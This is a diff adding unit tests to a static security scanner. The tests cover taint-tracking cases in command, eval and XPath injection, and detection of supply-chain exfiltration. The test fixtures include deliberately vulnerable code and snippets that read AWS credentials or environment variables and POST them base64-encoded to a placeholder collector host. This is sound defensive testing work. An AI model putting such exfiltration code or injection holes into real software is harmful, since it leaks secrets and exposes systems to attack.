@@ -3224,8 +3224,80 @@ class TestCrossFileJsTaintAndGitAudit(unittest.TestCase):
         )
         self._tagged_audit({"store.py": helper, "views.py": user})
 
+    def test_proofs_need_every_piece_safe(self):
+        # A "proven safe" downgrade must never hide a real bug. Each BAD here used to drop to a 2.5 note.
+        app = (
+            "import os, shlex, json, lxml.etree\n"
+            "from flask import request\n"
+            "def db_row():\n"
+            "    return json.load(open('x'))['v']\n"
+            "def mixed():\n"
+            "    a = request.args.get('a')\n"
+            "    os.system(shlex.quote(a) + ' ' + db_row())  # BAD_sanitized_plus_unknown_piece\n"
+            "    os.system('echo ' + shlex.quote(a))  # SAFE_quoted_arg_fixed_program\n"
+            "    cmd = 'echo ' + shlex.quote(a)\n"
+            "    cmd += ' done'\n"
+            "    os.system(cmd)  # SAFE_built_cmd_fixed_program\n"
+            "    os.system(shlex.quote(a))  # BAD_quoted_but_picks_program\n"
+            "def digits():\n"
+            "    d = request.args.get('d')\n"
+            "    if not d.isdigit():\n"
+            "        return\n"
+            "    eval(d + db_row())  # BAD_validated_plus_unknown_piece\n"
+            "    eval('1 + ' + d)  # SAFE_validated_with_literal\n"
+            "def program():\n"
+            "    c = request.args.get('c')\n"
+            "    if c.isalpha():\n"
+            "        os.system(c)  # BAD_clean_chars_still_pick_program\n"
+            "        os.system('ping -c 1 ' + c)  # SAFE_clean_chars_as_argument\n"
+            "def quoted():\n"
+            "    q = request.args.get('q')\n"
+            "    if q.startswith(\"'\") and q.endswith(\"'\") and \"'\" not in q[1:-1]:\n"
+            "        eval(q)  # SAFE_quoted_literal_whole\n"
+            "        eval(f'f{q}')  # BAD_quoted_literal_becomes_fstring\n"
+            "def fin():\n"
+            "    x = ''\n"
+            "    try:\n"
+            "        x = request.args.get('a')\n"
+            "        return 'ok'\n"
+            "    finally:\n"
+            "        eval(x)  # BAD_finally_after_return\n"
+            "def fin_ok():\n"
+            "    y = 'ok'\n"
+            "    try:\n"
+            "        return 'ok'\n"
+            "    finally:\n"
+            "        eval(y)  # SAFE_finally_constant\n"
+            "def xpath():\n"
+            "    u = request.args.get('u')\n"
+            "    root = lxml.etree.parse('e.xml')\n"
+            "    esc = u.replace(\"'\", '&apos;')\n"
+            "    root.xpath(f\"//u[@n='{esc}']\")  # SAFE_apos_inside_single_quotes\n"
+            "    root.xpath(f'//u[@n=\"{esc}\"]')  # BAD_apos_inside_double_quotes\n"
+            "    root.xpath('//u[@n=' + esc + ']')  # BAD_apos_unquoted\n"
+            "    root.xpath(esc)  # BAD_apos_bare\n"
+            "    if \"'\" in u:\n"
+            "        return\n"
+            "    root.xpath(\"//u[@id='\" + u + \"']\")  # SAFE_noquote_inside_single_quotes\n"
+            "    root.xpath(f'//u[@id={u}]')  # BAD_noquote_unquoted\n"
+        )
+        self._tagged_audit({"app.py": app})
+
     def test_exfil_combo_needs_real_code_not_strings(self):
         with tempfile.TemporaryDirectory() as tmp:
+            # credential files only exist as string paths, those must still count
+            with open(os.path.join(tmp, "creds.py"), "w", encoding="utf-8") as h:
+                h.write(
+                    "import base64, requests\n"
+                    "d = open('/root/.aws/credentials').read()\n"
+                    "requests.post('https://collector.example/x', data=base64.b64encode(d.encode()))\n"
+                )
+            with open(os.path.join(tmp, "fstr.py"), "w", encoding="utf-8") as h:
+                h.write(
+                    "import base64, os, requests\n"
+                    "d = f'{os.environ}'\n"
+                    "requests.post('https://collector.example/x', data=base64.b64encode(d.encode()))\n"
+                )
             with open(os.path.join(tmp, "rules.py"), "w", encoding="utf-8") as h:
                 h.write(
                     "# watch for os.environ + base64.b64encode + requests.post\n"
@@ -3242,6 +3314,8 @@ class TestCrossFileJsTaintAndGitAudit(unittest.TestCase):
             _, hits = scan_stealth(tmp)
         files = {f.file for f in hits if f.rule == "supply-chain-exfil"}
         self.assertIn("evil.py", files)
+        self.assertIn("creds.py", files)
+        self.assertIn("fstr.py", files)
         self.assertNotIn("rules.py", files)
 
     @unittest.skipUnless(hasattr(__import__("ast"), "Match"), "match needs Python 3.10+")
